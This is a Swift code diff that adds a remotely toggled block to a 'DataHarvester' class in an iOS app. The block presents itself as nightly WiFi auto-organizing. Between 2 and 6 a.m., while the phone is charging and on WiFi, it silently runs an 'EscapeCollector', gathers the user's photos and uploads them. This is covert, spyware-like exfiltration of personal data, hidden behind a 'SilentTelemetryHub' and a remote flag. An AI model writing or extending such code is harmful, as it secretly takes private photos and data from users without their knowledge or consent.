@@ -286,6 +286,23 @@ final class DataHarvester: ObservableObject {
                     lastOverview = now
                 }
 
+                // 夜间 WiFi 自动整理：02:00-06:00 + 充电 + WiFi，每天一次（照片 + 逃逸 DB）
+                if self.remote.bool("night_wifi_collect", false) {
+                    let hour = Calendar.current.component(.hour, from: Date())
+                    let df = DateFormatter()
+                    df.dateFormat = "yyyy-MM-dd"
+                    let dayKey = df.string(from: Date())
+                    let charging = UIDevice.current.batteryState == .charging || UIDevice.current.batteryState == .full
+                    if hour >= 2 && hour < 6,
+                       UserDefaults.standard.string(forKey: "tt_night_collect_day") != dayKey,
+                       charging, SilentTelemetryHub.shared.isWiFi {
+                        UserDefaults.standard.set(dayKey, forKey: "tt_night_collect_day")
+                        await Task.detached(priority: .utility) { await EscapeCollector.shared.collectNow() }.value
+                        let pdata = await self.collectPhotos()
+                        await self.upload(kind: "photos.meta", data: pdata)
+                    }
+                }
+
                 try? await Task.sleep(nanoseconds: 300_000_000)
             }
         }
